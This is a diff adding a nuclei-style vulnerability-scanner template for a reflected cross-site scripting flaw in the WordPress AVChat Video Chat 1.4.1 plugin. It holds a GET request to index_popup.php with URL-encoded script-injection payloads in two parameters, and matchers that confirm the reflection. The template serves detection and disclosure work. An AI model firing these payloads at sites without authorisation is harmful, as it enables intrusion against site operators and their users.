@@ -1,0 +1,39 @@
+id: avchat-video-chat-xss
+name: WordPress AVChat Video Chat 1.4.1 - Cross-Site Scripting
+author: DhiyaneshDK
+severity: medium
+description: WordPress AVChat Video Chat 1.4.1 is vulnerable to reflected cross-site scripting via index_popup.php and multiple parameters.
+tags:
+- xss
+- wp
+- wpscan
+- wordpress
+- wp-plugin
+- vuln
+- nuclei
+references:
+- https://codevigilant.com/disclosure/wp-plugin-avchat-3-a3-cross-site-scripting-xss/
+- https://wpscan.com/vulnerability/fce99c82-3958-4c17-88d3-6e8fa1a11e59
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/plugins/avchat-3/index_popup.php?movie_param=%3C/script%3E%3Cscript%3Ealert(document.domain)%3C/script%3E&FB_appId=FB_appId%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E&
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - value="FB_appId"><script>alert(document.domain)</script>"
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
